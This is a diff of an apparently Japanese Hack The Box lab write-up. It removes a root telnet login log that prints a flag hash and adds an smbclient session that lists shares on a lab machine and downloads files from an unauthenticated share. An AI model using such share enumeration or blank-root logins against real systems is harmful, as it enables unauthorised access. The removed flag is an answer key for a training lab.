@@ -40,33 +40,32 @@ IDはrootで入れた。flag.txtはホームディレクトリにあって、
 root権限なのでそのまま取れた。
 
 ```text
-Meow login: root
-Welcome to Ubuntu 20.04.2 LTS (GNU/Linux 5.4.0-77-generic x86_64)
+┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
+└──╼ $smbclient -L 10.129.185.108 
+Enter WORKGROUP\htb-meruneru's password: 
 
- * Documentation:  https://help.ubuntu.com
- * Management:     https://landscape.canonical.com
- * Support:        https://ubuntu.com/advantage
+	Sharename       Type      Comment
+	---------       ----      -------
+	ADMIN$          Disk      Remote Admin
+	C$              Disk      Default share
+	IPC$            IPC       Remote IPC
+	WorkShares      Disk     
 
-  System information as of Thu 11 Nov 2021 12:45:23 PM UTC
+┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
+└──╼ $smbclient  //10.129.185.108/WorkShares
+Enter WORKGROUP\htb-meruneru's password: 
+Try "help" to get a list of possible commands.
+smb: \> 
+smb: \> ls
+  .                                   D        0  Mon Mar 29 08:22:01 2021
+  ..                                  D        0  Mon Mar 29 08:22:01 2021
+  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
+  James.P                             D        0  Thu Jun  3 08:38:03 2021
 
-  System load:  0.0               Processes:             139
-  Usage of /:   41.7% of 7.75GB   Users logged in:       0
-  Memory usage: 4%                IPv4 address for eth0: 10.129.185.217
-  Swap usage:   0%
+smb: \> get Amy.J\worknotes.txt 
+getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
+smb: \> get James.P\flag.txt 
+getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
+smb: \> 
 
-
-75 updates can be applied immediately.
-31 of these updates are standard security updates.
-To see these additional updates run: apt list --upgradable
-
-
-The list of available updates is more than a week old.
-To check for new updates run: sudo apt update
-
-Last login: Mon Sep  6 15:15:23 UTC 2021 from 10.10.14.18 on pts/0
-root@Meow:~# ls
-flag.txt  snap
-root@Meow:~# 
-root@Meow:~# cat flag.txt 
-b40abdfe23665f766f9c61ecba8a4c19
 ```
